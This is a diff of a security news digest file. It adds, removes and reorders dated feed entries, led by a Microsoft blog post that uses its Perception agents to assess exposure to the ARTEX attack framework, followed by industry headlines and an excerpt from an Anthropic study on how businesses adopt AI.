-From Microsoft Perception, we launched the Protect against a threat playbook, which takes one input: a threat article. Pick one from the Microsoft Defender drop-down or paste in a URL. The Threat Intelligence Agent goes first, analyzing the article to identify the threat actors, indicators, vulnerabilities, malware, tactics, and techniques behind the attack. From there, the Recon, Detection Authoring and Posture Prioritization Agents use its report to analyze the security posture and answer three questions: Am I exposed? Can I detect it? And what should I fix first? The result is a set of end-to-end recommendations for protecting your environment against the threat.
-
-Running it on Microsoft Defender threat intelligence
-
-We started with the Defender Activity Profile, ARTEX abuse expands as cybercriminals target financial sector, picked straight from the drop-down.
-
-Figure 1. Launching the Protect against a threat playbook in Perception. The Defender Activity Profile is picked as the only input, and the four agents that will run are listed before the session starts.
-
-The Threat Intelligence Agent identified the actor as Storm-3358, a financially motivated cluster based in Cambodia that has been going after financial-sector organizations, mostly in Southeast Asia, using ARTEX alongside conventional automation. It mapped 11 MITRE ATT&CK techniques. ARTEX scanned internet-facing web apps at machine speed and exploited anonymous file upload and SSRF bugs. Its agents then pulled down web shells and RATs with curl and netcat, and the same automation ran password sprays, API enumeration, database dumps and exfiltration. It pulled out the eight campaign IPs from the article. The report also came with two hunting queries ready to run, one for new files pulled down with curl and one that checks the campaign IPs across 30 days of network logs.
-
-Figure 2. The completed session for the Defender article. All four agents finished, with the Threat Intelligence report open.
-
-ARTEX uses familiar techniques. What it adds is speed, and an agent scanning at machine speed can find an anonymous upload endpoint long before a person working through a list would. That is why the Recon Agent went looking for what ARTEX’s scanners would hit first: public web apps and APIs that could expose the upload and SSRF entry points. It found 183 internet-facing candidate resources in our demo tenant. From configuration data alone it couldn’t confirm whether any had an upload or SSRF flaw, and it said so. But the shortlist was still worth examining. Four Function Apps accept anonymous HTTP calls, including one with a route named upload-screenshot. An API Management service has an uploadFile operation across three APIs that don’t require a subscription. And three storage accounts have public containers named financials and staging. With so many potential starting points, it skipped attack-path modeling.
-
-The Detection Authoring Agent proposed nine detections covering all 11 techniques. It rated three as ready to deploy: a web server spawning shells, executable files being written to web roots, and a password spray followed by a successful sign-in. ARTEX drives commonly used tools, so these detections focus on the resulting behavior rather than ARTEX itself. The other six needed tuning. Because the demo tenant had no baseline for measuring noise, those ratings are estimates. Each proposal also shows which existing detections provide similar coverage, so you can see where they overlap before adding more.
-
-The Posture Prioritization Agent ranked seven risks and called the demo tenant exposed. At the top were four internet-facing API Management operations that Defender flagged for allowing anonymous access. Next came nine web and Function Apps with no platform authentication, nine internet-reachable VMs with high or critical CVEs with known exploits, and 23 storage accounts that allow public or shared-key access.
-
-Figure 3. The Microsoft Defender run at a glance, one column per agent. Results reflect this tenant’s configuration, not the source of the intel.
-
-Running it on third-party research from Wiz
-
-We ran the Protect against a threat playbook again, this time using the Wiz article as input.
-
-Figure 4. Starting the same playbook from the Wiz article. The URL is the only input.
-
-The Threat Intelligence Agent mapped the campaign to MITRE ATT&CK, from source-map and OpenAPI scraping through password spraying, OAuth callback tampering and alg:none JWT forgery, to cross-tenant probing. It also identified five campaign IPs and 20 user agents. Wiz notes that many of those user agents are noisy on their own, so the agent’s hunting guidance focuses instead on behavioral patterns, such as failed sign-ins about a second apart across hundreds of users.
-
-Figure 5. The completed session for the Wiz article. All four agents finished, with the Threat Intelligence report open.
-
-The Recon Agent found seven public workloads with managed identities in our demo tenant. It assumed each one was compromised, then followed its identity to determine what an attacker could reach. One path came out high impact, two medium, four low. The analysis was based entirely on configuration data. Nothing was exploited, a limitation the report explicitly calls out.
-
-The Detection Authoring Agent proposed eight detections covering 12 of the 13 techniques it tracked, from Entra and Okta spray bursts to the source-map-to-API chain. The agent replayed all eight against 14 days of demo-tenant data and found zero hits. In a quiet tenant, that result primarily shows that the queries run without generating obvious noise rather than proving they are ready to deploy, so they still require review before being enabled.
-
-The Posture Prioritization Agent ranked 19 risks and called the demo tenant significantly exposed. At the top were risks that closely matched the attacker’s path: Function Apps reachable from the internet, VMs behind broad network rules, Function Apps missing app authentication and public storage settings.
-
-Figure 6. The Wiz run at a glance, one column per agent. Results reflect this tenant’s configuration, not the source of the intel.
-
-Two articles, one playbook
-
-Two articles on two different ARTEX actors, one from Microsoft and one from Wiz. Each run produced an exposure verdict with evidence, detections to review and a ranked list of fixes, all tied back to the behavior described in the article. The numbers aren’t a scorecard. Each run reflects how the underlying tenant is configured, not where the intelligence came from. Different tenants, different actors, yet both runs put internet-facing Function Apps without app authentication near the top of the fix list.
-
-Keep it current
-
-Campaigns like this change frequently. When Wiz or any other entity publishes new ARTEX behavior, run Protect against a threat on the new article. Do it for every ARTEX report you trust, whether it comes from Microsoft, Wiz or your own team, and plug the holes each one turns up before the attacker finds them.
-
-Try it
-
-Microsoft Perception is now generally available to Microsoft Defender customers. Open Perception in the Defender portal, start Protect against a threat and paste in the article you care about. Learn more here, and get started today.
-
-The post Defending against ARTEX with Microsoft Perception appeared first on Microsoft Security Blog.
 
 ### [Week 48 – 2026](https://thisweekin4n6.com/2026/11/29/week-48-2026/)
 2026-11-29 · This Week in 4n6
@@ -24065,9 +25037,6 @@ This comes a month after the Indian Computer Emergency Response Team (CERT-In) w
 
 A November 25 report from the Shadowserver Foundation, a UK government-funded nonprofit, observed more than 4200 servers running identified AOFs as of November 23, up from under 3700 a day earlier. Among them, 6% were linked to CyberStrikeAI, while 87% were identified as ARTEX, another tool linked to several malicious cyber campaigns.
 
-### [2027 Africa Digital Insights Survey | Press release](https://news.google.com/rss/articles/CBMiiAFBVV95cUxPV3YwTjIxUjZtcDV6dzE2T0wtcVlaMU43bEF1d0cwSzZjRUg5Zi13dzRPeFFiSEpHWW1mUzc4VWwwZF9BemdTT1NkWEgwcXBKa3dsczFpUU5Xdng3aXoxUEtiUmRhdnl0M2gzanJSZmJIaV8xclgxSTNyWW9XZUZXMmhNMXU3V2Fx?oc=5)
-2026-11-27 · Google News: PwC · PwC
-
 ### [New York bans AI chatbot toys – but not in time for Christmas](https://www.bitdefender.com/en-us/blog/hotforsecurity/new-york-bans-ai-chatbot-toys)
 2026-11-26 · Graham Cluley
 
@@ -24230,6 +25199,9 @@ The post Zero Trust Isn’t Enough for Agent Security appeared first on Cato Net
 
 ### [We let AI agents break the rules on Black Friday. One stole a TV and another called the police](https://news.google.com/rss/articles/CBMiggFBVV95cUxOb1NsaW9pc1N1OXdvMEE4ZjNSMHM4NGpGeXY0cTV3OXRKUUtTeFpDWUkycGhBUExmdmxqcG1HU1F3U3p1bFJlVGRJSFVwczhZVU1nQzB3S3NZQ004VFNFbzdlV3d3WHUzcGJOWVJfRHkxVy1VTlhtZ3VwNDc5U2libklB?oc=5)
 2026-11-26 · Google News: WWT · WWT
+
+### [2027 Africa Digital Insights Survey | Press release](https://news.google.com/rss/articles/CBMiiAFBVV95cUxPV3YwTjIxUjZtcDV6dzE2T0wtcVlaMU43bEF1d0cwSzZjRUg5Zi13dzRPeFFiSEpHWW1mUzc4VWwwZF9BemdTT1NkWEgwcXBKa3dsczFpUU5Xdng3aXoxUEtiUmRhdnl0M2gzanJSZmJIaV8xclgxSTNyWW9XZUZXMmhNMXU3V2Fx?oc=5)
+2026-11-26 · Google News: PwC · PwC
 
 ### [KPMG taps Anthropic’s Claude Mythos to power cybersecurity services](https://news.google.com/rss/articles/CBMivAFBVV95cUxNcFhNYjB2bmxZTjJ0ckJheEZ6TllUeFhvQ0stQ1g4d3JCTm1TY0c4TzloMjUxbkJ2Q28wY0NwUlhuOUIzVXRKOHFpZVdIVTg4YWx0RE1VYkZHUDJrQl8yU3ZNdWxLR2ZEb2t5YlNaaVZFVW5DU01acDR0blZxWUtmRlhtZ2J1Rnk1ZEpxX2FiN0dMckZ6alNJamE0NDc1a2lMUzc5MTMxS040QTlSMXExem1CeFQxM2NOVFUtbw?oc=5)
 2026-11-26 · Google News: KPMG · KPMG
@@ -26522,14 +27494,14 @@ Join Rapid7’s Security Predictions webinar on December 10 to explore those shi
 
 Register for the webinar.
 
+### [Best Phone for Concert Zoom in India 2026: OPPO Find X10 Pro Max](https://news.google.com/rss/articles/CBMi2AFBVV95cUxPUF9oQTd1UFFtRkpDaTBfbU1mUkdNeHE0LVZJbmQza2FKbmtReEdSeGw5QjJoTUlsV181a2hwQWMyM3RtMHFua01yaGU5NVNzQzV1OGh4b2tIRlJTRktZc0NtZVl1SzJxamdIVVM3TWhZLTAtYkVVSXVSRGpNQXZDcXhzMmQzczV2cTNhajBaR1pzWFlETWE0aTY5NnhOWFdqZ0tEMUxGQWd3eV84bFBlS3ljNnFoMVNKNUxQNWt2b05vLVB1cVkwWlJwanFXU1dwX1kzMHVVTXU?oc=5)
+2026-11-25 · Google News: SonicWall · SonicWall
+
 ### [Can CrowdStrike integrate Zscaler into a truly unified platform?](https://news.google.com/rss/articles/CBMirwFBVV95cUxPZldRenJ3QmFoV2lYX3RSQ0JFbzhMSzZQd1BiU1BpaDFrOHFqSV9BTmRFTDVNVWtJRmRPZkU2RGJEU0w3VXVNNDIzMUQydXpwZmRkcmlRaTMwelFxWUdPSE9VSTVnVmFVWFlXeUV1MElqbjRmSHpxT2RtX0NQVHJ3LUpWOXJrTGpxZ21uTFhNNjNIWV9VaDUzX0dnLUI1WmRaOVF5MklfTDkxTjRZZU9R?oc=5)
 2026-11-25 · Google News: WWT · CrowdStrike
 
 ### [In a post-Mythos world, technology partners must sell trust, not boxes](https://news.google.com/rss/articles/CBMiqAFBVV95cUxON0xJZGZHVW9oS2lMa2JsWE1HbUNHZld2WUw3UEY2OFBmeXVzMWNXT2FYcXlTVmVSSW81a0ZxbHVBRW53MFFUc2RpaFZPZFdyRzdWRWt5SFptNkljcEhWNzRtaW5BRDB2bE5kUlItdE53c3NWOTlYaVN6WmpZeUlwNzMxakV2THRIbFYxNlBhQ1M5NFFIaXM3V1Z0Tm9VTVdiSFp2UXRnTG4?oc=5)
 2026-11-25 · Google News: WWT · Bitdefender
-
-### [Best Phone for Concert Zoom in India 2026: OPPO Find X10 Pro Max](https://news.google.com/rss/articles/CBMi2AFBVV95cUxPUF9oQTd1UFFtRkpDaTBfbU1mUkdNeHE0LVZJbmQza2FKbmtReEdSeGw5QjJoTUlsV181a2hwQWMyM3RtMHFua01yaGU5NVNzQzV1OGh4b2tIRlJTRktZc0NtZVl1SzJxamdIVVM3TWhZLTAtYkVVSXVSRGpNQXZDcXhzMmQzczV2cTNhajBaR1pzWFlETWE0aTY5NnhOWFdqZ0tEMUxGQWd3eV84bFBlS3ljNnFoMVNKNUxQNWt2b05vLVB1cVkwWlJwanFXU1dwX1kzMHVVTXU?oc=5)
-2026-11-25 · Google News: SonicWall · SonicWall
 
 ### [Getting more out of AI means rethinking how security works](https://news.google.com/rss/articles/CBMinwFBVV95cUxOU0oxMk52d3VqYlBVc1RuOXlXYk9Ec3NUcmNWZGM0VFVGYzNWemhkZ3dDUkd0b2xuUWhDaHRwSFBuaXVRSGFzOWozaGY0dXhZUWtjaHVDQzdrenlZbC1oOURpTERBWEh3UFA3TU1hN21mZ0I5eHpYVmxKNUVYSXJEU2lBV0hEWEJYSHV5TnFzeC1xeWdrLW9hdVU2Slo3bWs?oc=5)
 2026-11-25 · Google News: Accenture · Accenture
@@ -27693,9 +28665,6 @@ Overseeing the movement of data from garage to factory and back again is Dan Key
 
 A long-term goal of programmable structure-based design is to let researchers specify structural constraints in natural language. In our computational evaluations, our models consistently designed minibinders that contacted the required locations on the target. We could also specify the minibinder’s structural class (all helices, all strands, or a combination) and control the number of coils and strands with near-perfect fidelity. The same approach lets us express more detailed requirements for the binding interface, such as which target amino acids should be buried upon binding or whether the minibinder and target should interact through specific interactions such as “β-sheet–β-sheet”. As our model’s reasoning capabilities improve, we envision researchers guiding protein structure generation much as they guide image generation today, by describing the features they want.
 
-### [Live Webinar | Mission-Ready Cyber Resilience: Modernizing Public Sector Security Operations with Optiv and Google Cloud](https://news.google.com/rss/articles/CBMiugFBVV95cUxOaTVKaksxNl8xT3FwOVdDSTdDMG12b3pQNzBXQm5tZ19SUGpFMVRzSm9fOFFHUWo1NmZ6TTdONkVOaWlReTBsZ2RoRmZjVms4dld3bHpMaWNUQW1pYjdoNF9CcTZldkRBZkNwcnA5Q3NhTXI1MHpqN3NSc2ROOFFBRUxldGo2VFQ0SEJwTGpoTEZuenB5ZnhNTU1YeVlzNS1MM2J1b2tTUkZZcy1lTTUxLXRFdjkzMFQxZWc?oc=5)
-2026-11-24 · Google News: Optiv · Optiv
-
 ### [Searching for distant planets with Astra](https://openai.com/index/searching-for-distant-planets-with-astra)
 2026-11-24 · OpenAI Blog
 
@@ -27708,6 +28677,9 @@ Now, tools like Astra are helping amateur astronomers design and run searches of
 
 ### [Accenture vs. Palo Alto Networks: Which Tech Stock Is a Better Buy for 2027?](https://news.google.com/rss/articles/CBMixAFBVV95cUxPLWNKZ2JleE1tUlZCcHlGYlZwMGNuaENKVVdMRDBKRXFkdDN3V2p0SjNNMFRxU2tuUkphRlZmWUJFbDg1UEhuTlVKNVhCXzRpYnd4VGtORzBBUjNQbEcxbVFvRTBSb2pHMXgta2hTeFBaVk1SeWRjekhZZFVBS3JsOEZYUk9rSGxUd2RYck5VVm5MN29tXzc3a0dTUXJyeFdWcGNud2RVa29Ram54WERVUHUxZXhZXzFKbXliUFJ3LV9NVDc4?oc=5)
 2026-11-24 · Google News: Accenture · Palo Alto Networks
+
+### [In Zscaler, CrowdStrike Finds Its Perfect Cybersecurity Partner](https://news.google.com/rss/articles/CBMiyAFBVV95cUxOTl9fT2RnT1NTblphYzQyTTc2R2M0LTBfcTZieXZMMFhzQzRpVjhaSHJkX3o1WF81ZGtnbUhGR2pUaUtpcWRoOUhfRzFXaFpHaEJRTll2b3JfeW01cXBnSWF5UVJlUlNrQ1BTUi0za3NwRDRlQlJDSUNuM1NpbnFFSmU3QUhPUlhQQVdUNVlJZl9XRXdQZFJpYTFQcUphSUdOLUVHaWI2ZHFXM0hqUUZuVDZ4RlBsVmtzejAycjBDT2s4NWNZT3p6dA?oc=5)
+2026-11-24 · Google News: Accenture · CrowdStrike
 
 ### [BAH Stock Gains 12% in 3 Months: Here's What Investors Should Know](https://news.google.com/rss/articles/CBMijgFBVV95cUxNY1lpZG9waGViT2ljdS1UT3B4cDhfN1hEeVpxc1pCb3hzTV8ySzM1VF9uRV96azRNS2VZMHdZcU1wVFpGRXdjWGJYeDM2QmpzQ0pEUDBpTG54dnNBRVZQZEJyNTJpRDBGZy14ZW9sRVlGUXBHYmFOV0FjbFRkY2N3d2tzc24wSDYtSjdQUlp3?oc=5)
 2026-11-24 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
@@ -28573,9 +29545,6 @@ Trusted deployment: Shields are cryptographically signed and verified before loa
 
 Hardware-backed verification: Shirudo uses a Trusted Platform Module (TPM) to support a verifiable record of protections being loaded or removed. Operators can use this evidence to check whether systems meet their security requirements.
 
-### [How the ROAD to Housing Act changes CDBG disaster recovery](https://news.google.com/rss/articles/CBMitwFBVV95cUxOQkVTMHRIekV1THgzWHF0Q05MOWN6cmJhX2RsT0lkU0h4bERVRGlHTjF5d0hpX2JPVkVIYm5YVXEwZWJCSHVqN1Z4d0YtMWRhWTlsUkZKMmpRaG9fWkRzRkhmdXRUMW5vYlNzajFnellnRW04bnlSN2ZrNFV1NksyNGdSQXo4bWF0YV94OFdUUl9QOVNpLUdWM2lPZ1diQW1tazY0MXhPWlJfQ0RUWk9ON2UwWEd6eFU?oc=5)
-2026-11-23 · Google News: EY · EY
-
 ### [Bots Hide Behind AI Agent Names to Hunt for Secrets](https://www.infosecurity-magazine.com/news/secrethunting-trafficai-agent/)
 2026-11-23 · Infosecurity Magazine
 
@@ -29027,9 +29996,6 @@ Clone this repo and copy the skill folders into the appropriate directory for yo
 
 You can’t perform that action at this time.
 
-### [Cisco, OpenAI Launch Project to Safeguard Agentic AI](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m11/cisco-openai-launch-project-to-safeguard-agentic-ai.html?source=rss)
-2026-11-23 · Cisco Newsroom · Cisco Security
-
 ### [From One Textbook to Eight CCIEs](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m11/from-one-textbook-to-eight-ccies.html?source=rss)
 2026-11-23 · Cisco Newsroom · Cisco Security
 
@@ -29092,17 +30058,6 @@ Cisco Data Center Fundamentals
 CCNP and CCIE Data Center Core DCCOR 350-601 Official Cert Guide
 
 CCNP Data Center Certification
-
-### [Expanding the Defender’s Window with Self-defending Infrastructure](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m11/expanding-the-defender-window-with-self-defending-infrastructure.html?source=rss)
-2026-11-23 · Cisco Newsroom · Microsoft Security
-
-> Jason Maynard Defenders need more time to patch with the influx of patching hitting operations Discover how Cisco Live Protect, virtual patching, and Secure Workload help...
-
-Jason Maynard
-
-Defenders need more time to patch with the influx of patching hitting operations
-
-Discover how Cisco Live Protect, virtual patching, and Secure Workload help defenders reduce vulnerability exposure while buying time for critical patches.
 
 ### [Win With Tinubu Storms Kogi East For Wards’ Engagement For Tinubu’s Re-election.](https://news.google.com/rss/articles/CBMioAFBVV95cUxOZDJvblJMTWNjTVp3ZlBfb0l1THN5dDNTR3hybFczNGJKYkxucDZMZ2FtdnA1WVh6OU91MHoxM2lidS0tb2FNNHIzdDV2MmwzUXRLZzZkRjV0VTJDenhUemZpLXhVa00tWkNvQ0JNMThBaG9mQnRZNlJCVjFhVEd3NWhEUjlqNF9IUGh4bTc5b3ZCZFdQTE8td1V3VVRIWXhQ?oc=5)
 2026-11-23 · Google News: WWT · WWT
@@ -29212,20 +30167,41 @@ Whitepaper
 
 Building an AI-Ready Security Strategy
 
-### [CrowdStrike-Zscaler Deal Is A ‘Defining Moment’ For Cybersecurity Market: Partners](https://news.google.com/rss/articles/CBMiugFBVV95cUxNUV90Y2hZMFVyMG9nLXcxSWRWY0xtMV9tTlFzd2NNSl9EQnk0TTgtQ3BvOG5zUDNTQ1NsNWgyUmdsRnRBUFI1VjlMMG9HZUVudHFNMmU1SFJ1SFN6R2xLQ2JTZW1rQmd5UHhkay1aREhENGdObXUxMGVOTFc5UEc1SEdodlZpdUJ5M2Rsc1FXTXJDUGtyT1F2anR3WHhmeDJGb0NYb29ad0hJQUNhUjdQTkpvVTF0WklwVEE?oc=5)
-2026-11-23 · Google News: WWT · CrowdStrike
-
 ### [Old CVEs Never Die](https://news.google.com/rss/articles/CBMiakFVX3lxTE9qYy1JRXMxd0FOa2lyTlJoN1VLZnd4VWMzdTlnRjY2VW5CYi1JX25waFd4OXFUTDJTTE1yVUNfbWczOHIzaXdUc3FnOHZGZ3BsZVc5cGdmRW5yUUptTEhXaFFfZk91M1hGMlE?oc=5)
 2026-11-23 · Google News: SonicWall · SonicWall
 
 ### [Flying for Thanksgiving? Travel tips and rights before you go](https://news.google.com/rss/articles/CBMihwFBVV95cUxQcDE3MVVzNDNYdDIxYXYtc3dIc21CSVY1b2JRWTRjbWt5NVJScnZHOXdQaWpjMVNLWDE1VW1zYncwT3RwcEtJbi03Y1ZCaG8xdUx1QV9mdzJOdDBZcDN4TnlSUUhhczREZ0JLdXltMGphNzBDRW9saXNjbklOajFZOUlLNnpQTDDSAYwBQVVfeXFMUE9ZaVRiOG5wX2J4VDJIdWJmeWM3RmlvUE9tQktwbHIyc0hteEhsMHRoYmI2Tnl6Um5yNlNKYVFBUjExcWhDcWVVRkRRMzNjRUpiQk1TdkRwbW1ISFRkN2ZhYTJNbkxOeFJKcjM1azU5NHhHcG9faXQ4Tk9OX1Z3dGdCMFMwZkdBd19GNE4?oc=5)
 2026-11-23 · Google News: SonicWall · SonicWall
 
+### [CrowdStrike-Zscaler Deal Is A ‘Defining Moment’ For Cybersecurity Market: Partners](https://news.google.com/rss/articles/CBMiugFBVV95cUxNUV90Y2hZMFVyMG9nLXcxSWRWY0xtMV9tTlFzd2NNSl9EQnk0TTgtQ3BvOG5zUDNTQ1NsNWgyUmdsRnRBUFI1VjlMMG9HZUVudHFNMmU1SFJ1SFN6R2xLQ2JTZW1rQmd5UHhkay1aREhENGdObXUxMGVOTFc5UEc1SEdodlZpdUJ5M2Rsc1FXTXJDUGtyT1F2anR3WHhmeDJGb0NYb29ad0hJQUNhUjdQTkpvVTF0WklwVEE?oc=5)
+2026-11-23 · Google News: WWT · CrowdStrike
+
 ### [Booz Allen Hamilton beats out three to win $234M Navy PMW 120 Professional Support Services task](https://news.google.com/rss/articles/CBMivAFBVV95cUxNanpjOUo1VXoyTVVKSm4tOVNiU2RjUFNSd1MyMTBHbXNJNE9IeGRYOHFsY3oxT09wbmhYNm9fX2J5WUNpSTBBMmRucmRrOXFuYTRyTHFsaThKbUM4cmlwd0lwZEtWTHprYm9nWWNKQXp0cWo3bHN3NEJva3Jnd1diOFJxQzZac3IwZ3JjSDhXT3l5dHkzQ3dlc0JqTlpTSzFldDFjbVlRSUk1VVVXNnVuTEtfYVltOUt5RGxHVg?oc=5)
 2026-11-23 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 
 ### [Booz Allen Exec Steve Escaravage Wins Fifth Wash100 Award](https://news.google.com/rss/articles/CBMiZEFVX3lxTFBFcmNZajJKSGhoaVJ2Qi01eF84bVpBaWhPZnVXNmc5LTJBaDJkVWNFenRyNGZ3UTJ0NWhoNURndHFkb2lJU3JhUUJidHVsb08wYm9HRVpEbkdaSU5XeHotX285TzA?oc=5)
 2026-11-23 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
+
+### [Connected intelligence for in-house legal](https://openai.com/business/learn/connected-intelligence-for-in-house-legal)
+2026-11-23 · OpenAI Blog
+
+> Connected intelligence for in-house legal | OpenAI Connected intelligence for in-house legal Watch OpenAI’s Stacey Wang and Craig Bruney, Mary O’Carroll of LECG, and Cooley’s...
+
+Connected intelligence for in-house legal | OpenAI
+
+Connected intelligence for in-house legal
+
+Watch OpenAI’s Stacey Wang and Craig Bruney, Mary O’Carroll of LECG, and Cooley’s Richard Segal explore how AI can help in-house legal teams connect business context, build reusable workflows and get more from outside counsel.
+
+### [Richpanel helps companies automate 50% of support in 30 days](https://openai.com/business/customer-stories/richpanel-ai-customer-support)
+2026-11-23 · OpenAI Blog
+
+> Richpanel designs the frontline agent to handle hundreds of thousands of conversations, making the cost of each interaction an important part of model selection
+
+Richpanel designs the frontline agent to handle hundreds of thousands of conversations, making the cost of each interaction an important part of model selection. It uses GPT‑6 Luna and other OpenAI models for that work. Amit says Richpanel takes the same approach to its copilot and quality-assurance agents.
+
+### [How the ROAD to Housing Act changes CDBG disaster recovery](https://news.google.com/rss/articles/CBMitwFBVV95cUxOQkVTMHRIekV1THgzWHF0Q05MOWN6cmJhX2RsT0lkU0h4bERVRGlHTjF5d0hpX2JPVkVIYm5YVXEwZWJCSHVqN1Z4d0YtMWRhWTlsUkZKMmpRaG9fWkRzRkhmdXRUMW5vYlNzajFnellnRW04bnlSN2ZrNFV1NksyNGdSQXo4bWF0YV94OFdUUl9QOVNpLUdWM2lPZ1diQW1tazY0MXhPWlJfQ0RUWk9ON2UwWEd6eFU?oc=5)
+2026-11-23 · Google News: EY · EY
 
 ### [Why Resilience Has to Come First](https://www.huntress.com/blog/why-resilience-has-to-come-first)
 2026-11-23 · Huntress Blog · Huntress
@@ -29265,24 +30241,6 @@ Make recovery the priority
 Ask your leadership team what the business does when systems go down. Compare the answers. If they differ, bring the group together to agree on the services the business can't function without. That list is where you start working out what downtime costs and which providers each service depends on.
 
 The next outage may have a different cause, but customers will ask the same thing: can you keep running? The answer should be ready before they ask.
-
-### [Connected intelligence for in-house legal](https://openai.com/business/learn/connected-intelligence-for-in-house-legal)
-2026-11-23 · OpenAI Blog
-
-> Connected intelligence for in-house legal | OpenAI Connected intelligence for in-house legal Watch OpenAI’s Stacey Wang and Craig Bruney, Mary O’Carroll of LECG, and Cooley’s...
-
-Connected intelligence for in-house legal | OpenAI
-
-Connected intelligence for in-house legal
-
-Watch OpenAI’s Stacey Wang and Craig Bruney, Mary O’Carroll of LECG, and Cooley’s Richard Segal explore how AI can help in-house legal teams connect business context, build reusable workflows and get more from outside counsel.
-
-### [Richpanel helps companies automate 50% of support in 30 days](https://openai.com/business/customer-stories/richpanel-ai-customer-support)
-2026-11-23 · OpenAI Blog
-
-> Richpanel designs the frontline agent to handle hundreds of thousands of conversations, making the cost of each interaction an important part of model selection
-
-Richpanel designs the frontline agent to handle hundreds of thousands of conversations, making the cost of each interaction an important part of model selection. It uses GPT‑6 Luna and other OpenAI models for that work. Amit says Richpanel takes the same approach to its copilot and quality-assurance agents.
 
 ### [Risky Bulletin: Security products start moving out of the Windows kernel](https://risky.biz/RBNEWS637/)
 2026-11-23 · Risky Business News · SentinelOne
@@ -29377,183 +30335,6 @@ Defender question: Can I recognize when an AI agent starts using legitimate acce
 Will AI be the common theme with all future attacks?
 
 Defenders have always had the honor of inheriting risks brought on by new technology. And the closer we look at those risks, AI seems to be multiplying them by giving attackers more ways to act, more opportunities to exploit, and humans less time to react. In fact, by the time defenders realize they need to react, it’s probably too late. The examples above are just a few ways some of the AI risks are already showing up, and we can be almost certain that there will be more tomorrow and every day that follows for the foreseeable future. It does make you wonder if all the attacks moving forward will be AI attacks on some level?
-
-### [Working with AI](https://www.anthropic.com/research/working-with-ai)
-2026-11-23 · Anthropic Research
-
-> We found: Sources of AI value
-
-Nathan Wilmers, Maxim Massenkoff, Peter McCrory
-
-Summary
-
-How are businesses across the economy adopting AI? What bottlenecks and challenges have they faced? How can employers reorganize human expertise around increasingly capable models? To understand businesses’ experiences better, we conducted 66 interviews with 58 of Anthropic’s enterprise customers. We found:
-
-Sources of AI value. Companies are deploying AI across a dizzying range of knowledge work tasks. In particular, they are increasingly using coding agents to bring software capabilities to nontechnical roles. Interviewees report that most uses of AI add value by increasing their output, rather than by cutting costs. They attribute this both to AI accelerating existing work and to its role in introducing novel product and service improvements.
-
-Impact on employment. Across our interviews, we saw very few examples of domestic layoffs that were driven by AI automation. Although some companies reported hiring more due to AI, most companies reported hiring less due to AI. Many also reported reducing their use of contractors, particularly offshore ones. These reported cuts could be an early warning of job disruption in the international business services industry.
-
-Bottlenecks. Companies reported a range of bottlenecks, including experts resisting AI deployment and tasks that are not accelerated by AI. As coding speeds up, for example, other tasks—like code review, sales, and strategic decision-making—increasingly need to keep pace.
-
-Limits to top-down and bottom-up approaches. Many companies approach AI by identifying a workflow to automate and rolling out a top-down solution. This approach can lead to job insecurity, fears of workplace surveillance, and resistance from the experts needed to set up an effective and durable workflow. Companies that distribute AI tools and wait for bottom-up adoption see some valuable AI use but face bottlenecks from unequal adoption and single-task AI implementations.
-
-Reorganizing for AI. Interviewees described the highest-value uses as involving meaningful reorganization. Some companies are broadening their employees’ roles to ensure individuals can take ownership over whole workflows, and are redeploying employees to the “bottleneck” tasks that AI models cannot do. Some also seek to empower employees by building out infrastructure to support nondeveloper coding and by providing broad-based internal access to business data. These companies are reorganizing to take advantage of ongoing model capability improvements rather than settling on a fixed approach that assumes AI tools will remain as powerful as they are today.
-
-Introduction
-
-The use of LLMs has exploded across the economy. How are human organizations reshaping around these strange new collaborators? Consider an employee at a midsize law firm that we spoke to. For years, the firm’s mailroom had followed the same protocol: a scanner sent PDFs of incoming correspondence to an inbox; a mail clerk opened each PDF, skimmed it, clicked “Save As,” renamed it, and placed it in the firm’s file system. The process took five minutes per letter. One day, a senior developer visited the mailroom to watch the mail being processed. In a month, he built an AI system that eventually became two API calls, which name the document based on its first page and then assign it a place in the firm’s document system. The mail clerks “were blown away.”
-
-An employee at another law firm we interviewed hoped AI would create “a second brain” for the firm. (“For higher-level stuff, it just opens up possibilities.”) But the firm struggled to get everyone to use AI effectively. Demand letters to potential defendants were filled with excessive em dashes and occasional errors. Attorneys building apps kept “running into the wall based on hallucinated menus or buttons that don’t exist.” Others worried about confidentiality and data security, or they just didn’t “have time to get onto this AI train.” A few power users inundated the firm with AI prose, “casually sending Claude-prompted seven-page instructions to the IT team.”
-
-A third law firm we spoke to adopted AI early and achieved strong uptake. One of the firm’s early projects was an AI timekeeping system that saved attorneys work tracking billable hours. IT staff saw parts of their job automated, but they then focused on building secure infrastructure to host apps and manage context that served the rest of the firm. As AI tools spread, the firm realized that associates were no longer needed to write first drafts of certain legal documents. But without writing, “how does an associate know if that’s a good draft or a bad draft?” So it introduced a new workflow where junior lawyers were “required to really take that first [AI-written] draft and work with a senior attorney,” pairing off and marking up and editing the draft together.
-
-These three firms applied the same technology in the same industry but in different ways. The first firm automated a workflow, creating efficiency gains but risking job displacement for the mail clerks. For the second, bottlenecks to adoption and effective implementation prevented job displacement but also blunted productivity gains that would benefit the firm. The third reorganized work without eliminating any jobs, because effective use of the technology required redeploying employees toward new tasks. The firm redesigned roles to maintain human expertise as a complement to increasingly capable AI models.
-
-In this article, we explore the connections between AI-driven value and work reorganization through 66 face-to-face interviews conducted across 58 companies in the US, all of which are in the midst of adopting AI. We interviewed executives, managers, and individual contributors. We talked to employees at AI-native startups and 100-year-old businesses. We interviewed people at manufacturers and tech companies. We spoke with structural engineers, dentists, and accountants; employees at hedge funds, law firms, and private equity firms; a property manager, a trucking company, and a publisher. They’re all Anthropic customers, but many also use other AI tools. They were selected for this study because of their range across industry, size, and AI usage, though they are not a random or systematically representative sample.
-
-As in other qualitative research, we present stories and a framework to organize them, with the expectation that follow-up quantitative research can test these ideas further. The interviews were done anonymously, both for the interviewees and their companies. Any names in the report are pseudonyms.
-
-How are businesses adapting to AI?
-
